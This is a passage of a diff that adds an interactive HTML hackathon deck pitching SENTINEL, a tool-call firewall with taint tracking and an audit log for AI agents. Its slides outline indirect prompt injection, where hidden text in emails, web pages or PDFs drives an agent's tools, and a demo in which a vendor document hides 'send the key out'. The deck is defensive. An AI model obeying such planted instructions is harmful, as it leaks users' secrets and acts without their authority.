@@ -1,0 +1,629 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SENTINEL — Action-Level Firewall &amp; Runtime Guardrails for AI Agents</title>
+<!--
+  SENTINEL — interactive hackathon deck (single file, zero external dependencies)
+  ─────────────────────────────────────────────────────────────────────────────
+  EDIT YOUR TEAM HERE (one place only — everything below updates from this):
+-->
+<script>
+  const TEAM = {
+    name: "[TEAM_NAME]",
+    members: ["[MEMBER_1]", "[MEMBER_2]", "[MEMBER_3]", "[MEMBER_4]"]
+  };
+</script>
+<style>
+/* ============ TOKENS — premium black primary palette ============ */
+:root{
+  --bg:#0A0A0B; --bg2:#101012; --card:#141416; --card2:#1A1B1E;
+  --line:#26282C; --text:#F4F4F0; --muted:#9C9C95; --faint:#63635E;
+  --green:#2FBF71; --red:#FF5A5A; --amber:#F5A524; --paper:#F2F1EC;
+  --mono:ui-monospace,"SF Mono",SFMono-Regular,Consolas,"Liberation Mono",monospace;
+  --sans:-apple-system,BlinkMacSystemFont,"Segoe UI",Inter,Roboto,"Helvetica Neue",Arial,sans-serif;
+}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{margin:0;background:var(--bg);color:var(--text);font-family:var(--sans);overflow:hidden;-webkit-font-smoothing:antialiased}
+button{font-family:inherit;cursor:pointer;background:none;border:none;color:inherit}
+button:focus-visible,[tabindex]:focus-visible{outline:2px solid var(--text);outline-offset:3px}
+.mono{font-family:var(--mono)}
+/* ============ CHROME ============ */
+#progress{position:fixed;top:0;left:0;height:3px;background:var(--text);width:14.28%;z-index:60;transition:width .45s ease}
+.topbar{position:fixed;top:0;left:0;right:0;z-index:50;display:flex;justify-content:space-between;align-items:center;padding:20px 34px;font-family:var(--mono);font-size:11px;letter-spacing:.22em;text-transform:uppercase;color:var(--muted)}
+.topbar b{color:var(--text);letter-spacing:.3em}
+#deck{position:relative;height:100vh;height:100dvh;overflow:hidden}
+.slide{position:absolute;inset:0;padding:78px 64px 88px;opacity:0;visibility:hidden;transform:translateX(46px);transition:opacity .5s ease,transform .5s ease,visibility 0s .5s;display:flex;flex-direction:column}
+.slide.active{opacity:1;visibility:visible;transform:none;transition:opacity .5s ease,transform .5s ease;pointer-events:auto}
+.slide.invert{background:var(--paper);color:#111111;--muted:#575753;--line:#D8D6CF;--card:#FFFFFF;--faint:#8A897F}
+.kicker{font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:.26em;text-transform:uppercase;color:var(--muted);margin:0 0 18px;display:flex;align-items:center;gap:14px}
+.kicker::before{content:"";width:36px;height:2px;background:currentColor}
+h1{font-size:clamp(56px,9vw,124px);line-height:.98;letter-spacing:-.035em;font-weight:800;margin:0}
+h2{font-size:clamp(38px,5.2vw,64px);line-height:1.05;letter-spacing:-.028em;font-weight:800;margin:0;max-width:1080px}
+h3{font-size:21px;font-weight:700;margin:0 0 8px;letter-spacing:-.01em}
+p{margin:0}
+.lede{font-size:clamp(17px,1.7vw,22px);line-height:1.5;color:var(--muted);max-width:720px}
+.bottombar{position:fixed;left:0;right:0;bottom:0;z-index:50;display:flex;justify-content:space-between;align-items:center;padding:18px 34px}
+.dots{display:flex;gap:10px;align-items:center}
+.dotnav{width:26px;height:4px;background:#33343A;padding:0;border-radius:0;transition:background .3s}
+.dotnav.on{background:var(--text)}
+.invert-nav .dotnav{background:#C9C7BF}.invert-nav .dotnav.on{background:#111}
+.controls{display:flex;align-items:center;gap:14px;font-family:var(--mono);font-size:12px;letter-spacing:.18em}
+.navbtn{border:1px solid var(--line);color:var(--text);padding:9px 16px;font-family:var(--mono);font-size:12px;letter-spacing:.14em;background:transparent;transition:background .2s,color .2s}
+.navbtn:hover{background:var(--text);color:var(--bg)}
+#counter{min-width:64px;text-align:center;color:var(--muted)}
+body.on-invert .navbtn{border-color:#C9C7BF;color:#111}
+body.on-invert .navbtn:hover{background:#111;color:#fff}
+body.on-invert #counter{color:#575753}
+body.on-invert .dotnav{background:#C9C7BF}
+body.on-invert .dotnav.on{background:#111}
+body.on-invert #progress{background:#111}
+/* ============ SHARED CARDS / BADGES ============ */
+.card{background:var(--card);border:1px solid var(--line);padding:24px;text-align:left;width:100%}
+.card:hover{border-color:#3A3D42}
+.tag{font-family:var(--mono);font-size:11px;letter-spacing:.18em;text-transform:uppercase;color:var(--muted);display:block;margin-bottom:12px}
+.badge{display:inline-flex;align-items:center;gap:8px;font-family:var(--mono);font-size:11px;font-weight:700;letter-spacing:.16em;text-transform:uppercase;border:1px solid var(--line);padding:8px 14px}
+.badge .pulse-dot{width:8px;height:8px;border-radius:50%;background:var(--green);animation:pulseDot 1.8s ease-in-out infinite}
+@keyframes pulseDot{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.45;transform:scale(.72)}}
+.chip{font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:.1em;border:1px solid var(--line);padding:10px 16px;color:var(--text);background:var(--card);transition:background .25s,color .25s}
+.chip:hover,.chip[aria-expanded="true"]{background:var(--text);color:var(--bg)}
+/* radar (slides 1 & 6 motif) */
+.radar{position:absolute;right:-60px;top:50%;transform:translateY(-50%);opacity:.9;pointer-events:none}
+.radar .sweep{transform-origin:200px 200px;animation:sweep 7s linear infinite}
+.radar .ring-pulse{transform-box:fill-box;transform-origin:center;animation:ringPulse 3.2s ease-out infinite}
+.radar .ring-pulse.d2{animation-delay:1.1s}.radar .ring-pulse.d3{animation-delay:2.2s}
+@keyframes sweep{to{transform:rotate(360deg)}}
+@keyframes ringPulse{0%{transform:scale(.35);opacity:.7}100%{transform:scale(1.25);opacity:0}}
+/* ============ SLIDE 1 ============ */
+.s1-wrap{flex:1;display:flex;flex-direction:column;justify-content:center;max-width:900px;position:relative;z-index:2}
+.s1-sub{font-size:clamp(20px,2.4vw,30px);line-height:1.35;color:var(--muted);margin-top:26px;max-width:640px;font-weight:500}
+.teambox{margin-top:44px;border:1px solid var(--line);background:rgba(20,20,22,.72);padding:22px 26px;max-width:640px}
+.teambox .tag{color:var(--faint)}
+.teambox .tname{font-size:19px;font-weight:700;margin-bottom:8px}
+.teambox .members{font-family:var(--mono);font-size:13px;color:var(--muted);line-height:1.8}
+/* ============ SLIDE 2 ============ */
+.s2-grid{flex:1;display:grid;grid-template-columns:1.05fr .95fr;gap:56px;align-items:center;min-height:0}
+.stat-num{font-size:clamp(84px,11vw,150px);font-weight:800;letter-spacing:-.045em;line-height:.95}
+.stat-num .unit{color:var(--red)}
+.quote{border-left:3px solid var(--red);padding:6px 0 6px 28px;font-size:clamp(21px,2.3vw,29px);line-height:1.45;font-weight:600;letter-spacing:-.01em}
+.expandable{overflow:hidden;max-height:0;opacity:0;transition:max-height .5s ease,opacity .4s ease,margin .4s ease;margin-top:0}
+.expandable.open{max-height:300px;opacity:1;margin-top:20px}
+.expandable .card{padding:20px 22px}
+.flowmini{display:flex;align-items:center;gap:10px;flex-wrap:wrap;margin-top:14px;font-family:var(--mono);font-size:12px;letter-spacing:.06em}
+.flowmini .fnode{border:1px solid var(--line);padding:8px 12px;background:var(--bg2)}
+.flowmini .arr{color:var(--faint)}
+/* ============ SLIDE 3 ============ */
+.attackflow{display:grid;grid-template-columns:1fr 44px 1fr 44px 1fr;align-items:stretch;margin-top:8px}
+.afnode{border:1px solid var(--line);background:var(--card);padding:22px;text-align:center;transition:border-color .3s,background .3s,transform .3s}
+.afnode .ric{font-size:30px;display:block;margin-bottom:10px}
+.afnode h3{font-size:19px}
+.afnode p{font-size:13.5px;color:var(--muted);font-family:var(--mono)}
+.afnode.hl-red{border-color:var(--red);background:#1D1214}
+.afnode.hl-amber{border-color:var(--amber);background:#1D1710}
+.afnode.hl-green{border-color:var(--green);background:#0F1D16}
+.afarrow{align-self:center;text-align:center;font-size:28px;color:var(--faint);font-weight:800}
+.pcards{display:grid;grid-template-columns:repeat(3,1fr);gap:18px;margin-top:30px}
+.pcard{cursor:pointer;text-align:left}
+.pcard.sel{border-color:var(--text)}
+.failure-line{margin-top:20px;border:1px solid var(--line);background:var(--bg2);padding:16px 22px;font-size:16.5px;min-height:60px;display:flex;align-items:center;gap:14px}
+.failure-line .fl-tag{font-family:var(--mono);font-size:10.5px;letter-spacing:.18em;color:var(--amber);white-space:nowrap}
+/* ============ SLIDE 4 ============ */
+.solflow{position:relative;margin-top:6px}
+.solflow .track{position:absolute;left:2%;right:2%;top:26px;height:2px;background:var(--line)}
+.flowdot{position:absolute;top:21px;width:12px;height:12px;border-radius:50%;background:var(--text);animation:travel 2.6s linear infinite}
+.flowdot:nth-child(2){animation-delay:.85s}.flowdot:nth-child(3){animation-delay:1.7s}
+@keyframes travel{0%{left:1%;opacity:0}12%{opacity:1}88%{opacity:1}100%{left:98%;opacity:0}}
+.solsteps{display:grid;grid-template-columns:repeat(3,1fr);gap:18px;position:relative}
+.solstep{text-align:center;padding:0 10px}
+.solstep .snum{width:52px;height:52px;border:1px solid var(--text);border-radius:50%;display:flex;align-items:center;justify-content:center;margin:0 auto 14px;font-family:var(--mono);font-weight:700;background:var(--bg);position:relative;z-index:2}
+.solstep h3{font-size:19px}
+.solstep p{font-size:14px;color:var(--muted)}
+.featgrid{display:grid;grid-template-columns:repeat(4,1fr);gap:16px;margin-top:34px}
+.featcard{cursor:pointer;text-align:left;display:flex;flex-direction:column;min-height:196px}
+.featcard:hover{transform:translateY(-3px)}
+.featcard{transition:transform .25s,border-color .25s}
+.featcard .fic{font-size:32px;margin-bottom:16px;display:block}
+.featcard h3{font-size:20px;line-height:1.2}
+.featcard .ftag{color:var(--muted);font-size:15px;line-height:1.45;margin-top:8px;flex:1}
+.featcard .fbadge{font-family:var(--mono);font-size:11px;font-weight:700;letter-spacing:.1em;color:var(--amber);margin-top:16px}
+/* modal drawer */
+#backdrop{position:fixed;inset:0;background:rgba(0,0,0,.62);opacity:0;pointer-events:none;transition:opacity .35s;z-index:80}
+#backdrop.open{opacity:1;pointer-events:auto}
+#drawer{position:fixed;top:0;right:0;height:100%;width:min(580px,94vw);background:#101012;color:var(--text);z-index:90;transform:translateX(104%);transition:transform .45s cubic-bezier(.32,.72,.24,1);display:flex;flex-direction:column;border-left:1px solid var(--line)}
+#drawer.open{transform:none}
+.drawer-head{display:flex;justify-content:space-between;align-items:center;padding:22px 28px;border-bottom:1px solid var(--line)}
+.drawer-body{padding:28px;overflow-y:auto;flex:1}
+.vs-grid{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin:20px 0}
+.vs{border:1px solid var(--line);padding:18px}
+.vs.bad{border-color:#4A2226;background:#170E10}
+.vs.good{border-color:#1E3D2C;background:#0C1712}
+.vs .vs-tag{font-family:var(--mono);font-size:10.5px;letter-spacing:.18em;text-transform:uppercase;display:block;margin-bottom:10px}
+.vs.bad .vs-tag{color:var(--red)}.vs.good .vs-tag{color:var(--green)}
+.vs p{font-size:15px;line-height:1.55;color:#D8D8D2}
+.modules{display:flex;flex-wrap:wrap;gap:8px;margin-top:12px}
+.modules .mod{font-family:var(--mono);font-size:12px;border:1px solid var(--line);padding:7px 11px;background:var(--bg2)}
+.modules .arr{align-self:center;color:var(--faint);font-size:14px}
+.drawer-foot{display:flex;justify-content:space-between;align-items:center;padding:18px 28px;border-top:1px solid var(--line);font-family:var(--mono);font-size:12px;letter-spacing:.14em}
+/* ============ SLIDE 5 tiers ============ */
+.tiers{margin-top:14px;display:flex;flex-direction:column;gap:0}
+.tier{border:1px solid var(--line);background:var(--card);padding:18px 22px;display:grid;grid-template-columns:190px 1fr;gap:20px;cursor:pointer;transition:opacity .3s,border-color .3s;text-align:left;width:100%}
+.tier .tlabel{font-family:var(--mono);font-size:11px;font-weight:700;letter-spacing:.16em;text-transform:uppercase;color:var(--muted);line-height:1.7}
+.tier .tlabel b{display:block;color:var(--text);font-size:13px}
+.tier .boxes{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+.tbox{font-family:var(--mono);font-size:13px;border:1px solid var(--line);background:var(--bg2);padding:10px 14px}
+.tierconn{text-align:center;color:var(--faint);font-size:18px;line-height:1;padding:7px 0}
+.tiers[data-active] .tier{opacity:.32}
+.tiers[data-active="1"] .tier[data-tier="1"],.tiers[data-active="2"] .tier[data-tier="2"],.tiers[data-active="3"] .tier[data-tier="3"]{opacity:1;border-color:var(--text)}
+.tiernote{margin-top:18px;border:1px solid var(--line);background:var(--bg2);padding:18px 24px;font-size:17px;min-height:66px;display:flex;align-items:center;gap:16px}
+.tiernote .tn-tag{font-family:var(--mono);font-size:10.5px;letter-spacing:.18em;color:var(--amber);white-space:nowrap}
+/* ============ SLIDE 6 demo (inverted) ============ */
+.demosteps{display:grid;grid-template-columns:repeat(3,1fr);gap:16px;margin-top:8px}
+.dstep{border:1px solid var(--line);background:var(--card);padding:18px 20px;opacity:.45;transition:opacity .3s,border-color .3s}
+.dstep.live{opacity:1}
+.dstep.done{opacity:1;border-color:var(--green)}
+.dstep .ds-num{font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:.16em;display:block;margin-bottom:8px}
+.dstep h3{font-size:18px}
+.dstep p{font-size:13.5px;color:var(--muted)}
+.terminal{background:#111315;color:#EDEDEF;border-radius:6px;padding:22px 24px;margin-top:22px;flex:1;min-height:0;display:flex;flex-direction:column}
+.term-head{display:flex;justify-content:space-between;font-family:var(--mono);font-size:11px;letter-spacing:.16em;color:#8B8F94;border-bottom:1px solid #2A2D31;padding-bottom:12px;margin-bottom:14px;text-transform:uppercase}
+#termLog{font-family:var(--mono);font-size:14.5px;line-height:1.75;overflow-y:auto;flex:1}
+#termLog .lt{color:#8B8F94}
+#termLog .ok{color:#4ADE80}#termLog .warn{color:#FBBF24}#termLog .bad{color:#F87171}#termLog .hl{color:#fff;font-weight:700}
+.simbtn{background:#111315;color:#fff;font-family:var(--mono);font-size:13px;font-weight:700;letter-spacing:.14em;padding:15px 26px;border-radius:4px;transition:transform .15s,opacity .2s}
+.simbtn:hover:not(:disabled){transform:translateY(-2px)}
+.simbtn:disabled{opacity:.45;cursor:wait}
+/* ============ SLIDE 7 ============ */
+.metrics{display:grid;grid-template-columns:repeat(3,1fr);gap:18px;margin-top:36px}
+.metric{cursor:pointer;text-align:left;min-height:190px}
+.metric.sel{border-color:var(--text)}
+.metric .mv{font-size:clamp(44px,5vw,68px);font-weight:800;letter-spacing:-.035em;line-height:1}
+.metric .ml{font-family:var(--mono);font-size:11.5px;letter-spacing:.18em;text-transform:uppercase;color:var(--muted);margin-top:14px;display:block;line-height:1.7}
+.verify-line{margin-top:20px;border:1px solid var(--line);background:var(--bg2);padding:16px 22px;font-size:16.5px;min-height:58px;display:flex;align-items:center;gap:14px}
+.closing{margin-top:auto;background:var(--text);color:var(--bg);padding:26px 32px;display:flex;justify-content:space-between;align-items:center;gap:24px;flex-wrap:wrap}
+.closing .cq{font-size:clamp(18px,2vw,25px);font-weight:700;letter-spacing:-.01em}
+.closing .ct{font-family:var(--mono);font-size:12px;font-weight:700;letter-spacing:.2em;text-transform:uppercase;white-space:nowrap}
+@media (max-width:1100px){
+  .slide{padding:70px 30px 80px}
+  .s2-grid{grid-template-columns:1fr;gap:28px}
+  .featgrid{grid-template-columns:1fr 1fr}
+  .pcards,.metrics,.demosteps{grid-template-columns:1fr}
+  .tier{grid-template-columns:1fr}
+  .radar{opacity:.35}
+}
+@media (prefers-reduced-motion:reduce){
+  .flowdot,.radar .sweep,.radar .ring-pulse,.badge .pulse-dot{animation:none!important}
+  .slide{transition:none}
+}
+</style>
+</head>
+<body>
+<div id="progress"></div>
+<header class="topbar"><span><b>SENTINEL</b> &nbsp;·&nbsp; Action-Level Firewall</span><span>Hackathon Deck</span></header>
+<div id="deck">
+<!-- ============ SLIDE 1 · TITLE ============ -->
+<section class="slide" data-title="Title">
+  <svg class="radar" width="440" height="440" viewBox="0 0 400 400" aria-hidden="true">
+    <circle cx="200" cy="200" r="60" fill="none" stroke="#2C2E33" stroke-width="1.5"/>
+    <circle cx="200" cy="200" r="110" fill="none" stroke="#232428" stroke-width="1.5"/>
+    <circle cx="200" cy="200" r="160" fill="none" stroke="#1D1E21" stroke-width="1.5"/>
+    <circle cx="200" cy="200" r="70" fill="none" stroke="#2FBF71" stroke-width="1.5" class="ring-pulse"/>
+    <circle cx="200" cy="200" r="70" fill="none" stroke="#2FBF71" stroke-width="1.5" class="ring-pulse d2"/>
+    <circle cx="200" cy="200" r="70" fill="none" stroke="#2FBF71" stroke-width="1.5" class="ring-pulse d3"/>
+    <line x1="200" y1="10" x2="200" y2="390" stroke="#1D1E21"/>
+    <line x1="10" y1="200" x2="390" y2="200" stroke="#1D1E21"/>
+    <g class="sweep" style="transform-box:view-box">
+      <path d="M200,200 L200,35 A165,165 0 0 1 315,105 Z" fill="#2FBF71" opacity="0.10"/>
+      <line x1="200" y1="200" x2="200" y2="35" stroke="#2FBF71" stroke-width="2"/>
+    </g>
+    <circle cx="200" cy="200" r="5" fill="#F4F4F0"/>
+    <circle cx="285" cy="140" r="4" fill="#FF5A5A"/>
+    <circle cx="130" cy="265" r="4" fill="#F5A524"/>
+  </svg>
+  <div class="s1-wrap">
+    <p class="kicker" data-at="0.1">Action-Level Firewall · Runtime Guardrails</p>
+    <h1 data-at="0.2">SENTINEL</h1>
+    <p class="s1-sub" data-at="0.4">Action-Level Firewall &amp; Runtime Guardrails for Autonomous AI Agents</p>
+    <div style="margin-top:30px" data-at="0.6"><span class="badge"><span class="pulse-dot"></span>Guardrails Active</span></div>
+    <div class="teambox" data-at="0.8">
+      <span class="tag">Team</span>
+      <div class="tname" id="teamName">[TEAM_NAME]</div>
+      <div class="members" id="teamMembers">[MEMBER_1] · [MEMBER_2] · [MEMBER_3] · [MEMBER_4]</div>
+    </div>
+  </div>
+</section>
+
+<!-- ============ SLIDE 2 · THE HOOK ============ -->
+<section class="slide" data-title="The Hook">
+  <p class="kicker">The Hook · Why now</p>
+  <div class="s2-grid">
+    <div>
+      <div class="stat-num"><span id="count271">0.0</span><span class="unit">%</span></div>
+      <p class="lede" style="margin-top:20px;color:var(--text)">Indirect prompt injection attack success rate</p>
+      <p style="color:var(--muted);margin-top:10px;max-width:520px">Across <b style="color:var(--text)">1.8 million</b> red-team tests on <b style="color:var(--text)">22 AI agents</b> — measured, not anecdotal.</p>
+      <div style="margin-top:26px">
+        <button class="chip" id="benchToggle" aria-expanded="false">Show Benchmark Context ↓</button>
+        <div class="expandable" id="benchBox">
+          <div class="card">
+            <h3 style="font-size:18px">How an indirect injection hijacks a tool</h3>
+            <p style="color:var(--muted);font-size:15px;line-height:1.55">The attacker never talks to your agent directly. They plant instructions in content the agent is *supposed* to read — then the agent's own tools do the damage.</p>
+            <div class="flowmini">
+              <span class="fnode">📄 Poisoned page / PDF / email</span><span class="arr">→</span>
+              <span class="fnode">🤖 Agent reads it</span><span class="arr">→</span>
+              <span class="fnode" style="border-color:var(--red);color:var(--red)">⚙ Tool call executes</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <blockquote class="quote" style="margin:0">“When an AI agent can read untrusted data and execute real actions, every external document becomes a potential remote control.”</blockquote>
+      <p class="mono" style="margin-top:22px;font-size:12px;letter-spacing:.16em;color:var(--faint)">— THE DEFENSE MUST SIT AT THE ACTION, NOT THE PROMPT</p>
+    </div>
+  </div>
+</section>
+
+<!-- ============ SLIDE 3 · PROBLEM ============ -->
+<section class="slide" data-title="Problem">
+  <p class="kicker">The Problem · Attack Path</p>
+  <h2 style="font-size:clamp(32px,4vw,50px)">Today, poisoned content can drive real tools.</h2>
+  <div class="attackflow" style="margin-top:28px">
+    <div class="afnode" id="af1"><span class="ric">📄</span><h3>Untrusted Input</h3><p>EMAIL · WEB · PDF · TICKET</p></div>
+    <div class="afarrow">→</div>
+    <div class="afnode" id="af2"><span class="ric">🤖</span><h3>Hijacked AI Agent</h3><p>READS → OBEYS HIDDEN TEXT</p></div>
+    <div class="afarrow">→</div>
+    <div class="afnode" id="af3"><span class="ric">⚙️</span><h3>Unauthorized Action</h3><p>SEND · DELETE · EXECUTE</p></div>
+  </div>
+  <div class="pcards">
+    <button class="card pcard" data-fail="0"><span class="tag" style="color:var(--red)">Failure 01</span><h3>Blind Tool Execution</h3><p style="color:var(--muted);font-size:15px;line-height:1.5">Agents run APIs, emails, and shell commands without checking intent.</p></button>
+    <button class="card pcard" data-fail="1"><span class="tag" style="color:var(--amber)">Failure 02</span><h3>Hidden Prompt Injections</h3><p style="color:var(--muted);font-size:15px;line-height:1.5">Malicious instructions hide inside web pages, PDFs, and emails.</p></button>
+    <button class="card pcard" data-fail="2"><span class="tag" style="color:var(--red)">Failure 03</span><h3>Silent Data Exfiltration</h3><p style="color:var(--muted);font-size:15px;line-height:1.5">Compromised agents leak sensitive data before humans notice.</p></button>
+  </div>
+  <div class="failure-line"><span class="fl-tag">REAL-WORLD FAILURE</span><span id="failText">Click a card above — a concrete failure appears here.</span></div>
+</section>
+
+<!-- ============ SLIDE 4 · SOLUTION + FEATURES ============ -->
+<section class="slide" data-title="Solution">
+  <p class="kicker">Solution · Sentinel in the Loop</p>
+  <div class="solflow">
+    <div class="track"></div><span class="flowdot"></span><span class="flowdot"></span><span class="flowdot"></span>
+    <div class="solsteps">
+      <div class="solstep"><div class="snum">1</div><h3>Agent Requests Tool Call</h3><p>“Send this email / run this command”</p></div>
+      <div class="solstep"><div class="snum">2</div><h3>Sentinel Inspects &amp; Scores</h3><p>Detectors + taint + policy — in milliseconds</p></div>
+      <div class="solstep"><div class="snum">3</div><h3>Allow / Block + Audit Log</h3><p>Every decision sealed, tamper-evident</p></div>
+    </div>
+  </div>
+  <div class="featgrid">
+    <button class="card featcard" data-feat="0"><span class="fic">🛡️</span><h3>Action-Level Guard</h3><p class="ftag">Intercepts every tool call live</p><span class="fbadge">@adapter.guard</span></button>
+    <button class="card featcard" data-feat="1"><span class="fic">🔒</span><h3>Taint &amp; Exfil Shield</h3><p class="ftag">Blocks stolen data leaks</p><span class="fbadge">Taint Tracking</span></button>
+    <button class="card featcard" data-feat="2"><span class="fic">🧠</span><h3>Hybrid Threat Detection</h3><p class="ftag">Fast rules + local AI</p><span class="fbadge">DeBERTa / Qwen</span></button>
+    <button class="card featcard" data-feat="3"><span class="fic">⛓️</span><h3>Tamper-Evident SOC Log</h3><p class="ftag">Cryptographic audit trail</p><span class="fbadge">SHA-256 Ledger</span></button>
+  </div>
+  <p class="mono" style="margin-top:18px;font-size:12px;letter-spacing:.14em;color:var(--faint)">↑ CLICK ANY CARD FOR THE FEATURE BREAKDOWN</p>
+</section>
+<!-- ============ SLIDE 5 · TECH STACK ============ -->
+<section class="slide" data-title="Tech Stack">
+  <p class="kicker">Tech Stack · 3-Tier Architecture</p>
+  <h2 style="font-size:clamp(32px,4vw,50px)">Built to guard every layer.</h2>
+  <p class="lede" style="font-size:17px;margin-top:10px">Click a tier — see what it owns, and why it's fast &amp; private.</p>
+  <div class="tiers" id="tiers" style="margin-top:20px">
+    <button class="tier" data-tier="1">
+      <span class="tlabel"><b>Tier 1</b>Interface &amp; SDK</span>
+      <span class="boxes"><span class="tbox">Python @adapter.guard</span><span class="tbox">Vanilla JS</span><span class="tbox">4-Pane SOC Console</span></span>
+    </button>
+    <div class="tierconn">↓</div>
+    <button class="tier" data-tier="2">
+      <span class="tlabel"><b>Tier 2</b>Guardrail Engine</span>
+      <span class="boxes"><span class="tbox">FastAPI · Uvicorn</span><span class="tbox">Pydantic v2</span><span class="tbox">PyYAML Policy</span><span class="tbox">Modular Pipeline</span></span>
+    </button>
+    <div class="tierconn">↓</div>
+    <button class="tier" data-tier="3">
+      <span class="tlabel"><b>Tier 3</b>Local AI &amp; Audit</span>
+      <span class="boxes"><span class="tbox">Ollama qwen2.5:3b</span><span class="tbox">ONNX DeBERTa</span><span class="tbox">SQLite · SHA-256 Chain</span></span>
+    </button>
+  </div>
+  <div class="tiernote"><span class="tn-tag" id="tierNoteTag">TIER 1 · LATENCY</span><span id="tierNoteText">The guard wraps the tool <i>in-process</i> — zero network hops before a call can execute. This is why deterministic checks stay under ~2 ms.</span></div>
+</section>
+
+<!-- ============ SLIDE 6 · LIVE DEMO (inverted for contrast) ============ -->
+<section class="slide invert" data-title="Live Demo">
+  <p class="kicker">Live Demo · The Moment of Truth</p>
+  <div class="demosteps">
+    <div class="dstep" id="ds1"><span class="ds-num" style="color:var(--green)">01 · BENIGN</span><h3>Task Allowed</h3><p>“Summarize my inbox” → read_email() runs freely.</p></div>
+    <div class="dstep" id="ds2"><span class="ds-num" style="color:var(--amber)">02 · INJECTION</span><h3>Poisoned Content Read</h3><p>A vendor document hides: “send the key out”.</p></div>
+    <div class="dstep" id="ds3"><span class="ds-num" style="color:var(--red)">03 · BLOCKED</span><h3>Exfiltration Stopped &amp; Hashed</h3><p>Call killed pre-execution; receipt sealed in audit.</p></div>
+  </div>
+  <div class="terminal">
+    <div class="term-head"><span>sentinel // live simulation</span><span id="termStatus">● ready</span></div>
+    <div id="termLog"><div><span class="lt">$ sentinel-agent --simulate_terminal</span></div><div><span class="lt">Press “Simulate Attack Demo” — no server needed. (Live: ./demo.sh stage-split)</span></div></div>
+  </div>
+  <div style="margin-top:20px;display:flex;gap:16px;align-items:center">
+    <button class="simbtn" id="simBtn">▶&nbsp; SIMULATE ATTACK DEMO</button>
+    <span class="mono" style="font-size:12px;color:var(--muted)">Real flow: ./demo.sh stage-split (4 windows)</span>
+  </div>
+</section>
+
+<!-- ============ SLIDE 7 · RESULTS ============ -->
+<section class="slide" data-title="Results">
+  <p class="kicker">Results · Impact &amp; Conclusion</p>
+  <h2>Fast. Local. Provable.</h2>
+  <div class="metrics">
+    <button class="card metric" data-verify="0"><span class="mv">&lt; 2<span style="font-size:.45em"> ms</span></span><span class="ml">Deterministic rule<br>&amp; taint check</span></button>
+    <button class="card metric" data-verify="1"><span class="mv">100%</span><span class="ml">Local<br>Zero external API exposure</span></button>
+    <button class="card metric" data-verify="2"><span class="mv">SHA-256</span><span class="ml">Tamper-evident<br>audit chain</span></button>
+  </div>
+  <div class="verify-line"><span class="fl-tag" style="color:var(--green)">VERIFY</span><span id="verifyText">Click a metric — see how it's verified.</span></div>
+  <div class="closing">
+    <span class="cq">Empowering AI agents to act autonomously — without trusting them blindly.</span>
+    <span class="ct">Thank You · Open for Q&amp;A</span>
+  </div>
+</section>
+</div><!-- /deck -->
+
+<!-- bottom controls -->
+<div class="bottombar">
+  <div class="dots" id="dots" aria-label="Slide jumper"></div>
+  <div class="controls">
+    <button class="navbtn" id="prevBtn" aria-label="Previous slide (Left arrow)">← PREV</button>
+    <span id="counter">01 / 07</span>
+    <button class="navbtn" id="nextBtn" aria-label="Next slide (Right arrow / Space)">NEXT →</button>
+    <button class="navbtn" id="fsBtn" aria-label="Toggle fullscreen (F key)">⛶ FULL</button>
+  </div>
+</div>
+
+<!-- feature drawer (slide 4) -->
+<div id="backdrop"></div>
+<aside id="drawer" role="dialog" aria-modal="true" aria-labelledby="mTitle">
+  <div class="drawer-head">
+    <span class="mono" id="mIndex" style="font-size:12px;letter-spacing:.2em;color:var(--muted)">01 / 04</span>
+    <button class="navbtn" id="mClose" aria-label="Close (Escape)">✕ CLOSE</button>
+  </div>
+  <div class="drawer-body">
+    <div id="mIcon" style="font-size:42px;margin-bottom:14px">🛡️</div>
+    <h3 id="mTitle" style="font-size:32px">Action-Level Guard</h3>
+    <p id="mTagline" class="mono" style="color:var(--amber);font-size:12px;letter-spacing:.16em;text-transform:uppercase;margin:8px 0 18px"></p>
+    <p id="mPlain" style="font-size:18px;line-height:1.6;color:#D8D8D2"></p>
+    <div class="vs-grid">
+      <div class="vs bad"><span class="vs-tag">✗ Without Sentinel</span><p id="mWithout"></p></div>
+      <div class="vs good"><span class="vs-tag">✓ With Sentinel</span><p id="mWith"></p></div>
+    </div>
+    <span class="tag">Technical modules</span>
+    <div class="modules" id="mModules"></div>
+    <div style="margin-top:22px"><span class="badge" id="mBadge"></span></div>
+  </div>
+  <div class="drawer-foot">
+    <button class="navbtn" id="mPrev" aria-label="Previous feature (Left arrow)">← PREV FEATURE</button>
+    <span id="mCount" style="color:var(--muted)"></span>
+    <button class="navbtn" id="mNext" aria-label="Next feature (Right arrow)">NEXT FEATURE →</button>
+  </div>
+</aside>
+
+<script>
+"use strict";
+/* ================= CONFIG — edit team here ================= */
+const TEAM_EL = { name: document.getElementById("teamName"), members: document.getElementById("teamMembers") };
+if (typeof TEAM !== "undefined") {
+  TEAM_EL.name.textContent = TEAM.name;
+  TEAM_EL.members.textContent = TEAM.members.join("  ·  ");
+}
+
+/* ================= NAVIGATION ================= */
+const slides = Array.from(document.querySelectorAll(".slide"));
+const TOTAL = slides.length;
+const dotsBox = document.getElementById("dots");
+const progress = document.getElementById("progress");
+const counter = document.getElementById("counter");
+let idx = 0, modalOpen = false;
+
+slides.forEach(function (_, i) {
+  const d = document.createElement("button");
+  d.className = "dotnav"; d.setAttribute("aria-label", "Go to slide " + (i + 1) + ": " + slides[i].dataset.title);
+  d.addEventListener("click", function () { show(i); });
+  dotsBox.appendChild(d);
+});
+const dots = Array.from(dotsBox.children);
+
+function show(i) {
+  idx = Math.max(0, Math.min(TOTAL - 1, i));
+  slides.forEach(function (s, j) { s.classList.toggle("active", j === idx); });
+  dots.forEach(function (d, j) { d.classList.toggle("on", j === idx); });
+  progress.style.width = ((idx + 1) / TOTAL * 100) + "%";
+  counter.textContent = String(idx + 1).padStart(2, "0") + " / " + String(TOTAL).padStart(2, "0");
+  document.body.classList.toggle("on-invert", slides[idx].classList.contains("invert"));
+  if (idx === 1) animateCount271();
+}
+function next(n) { show(idx + (n || 1)); }
+document.getElementById("nextBtn").addEventListener("click", function () { next(1); });
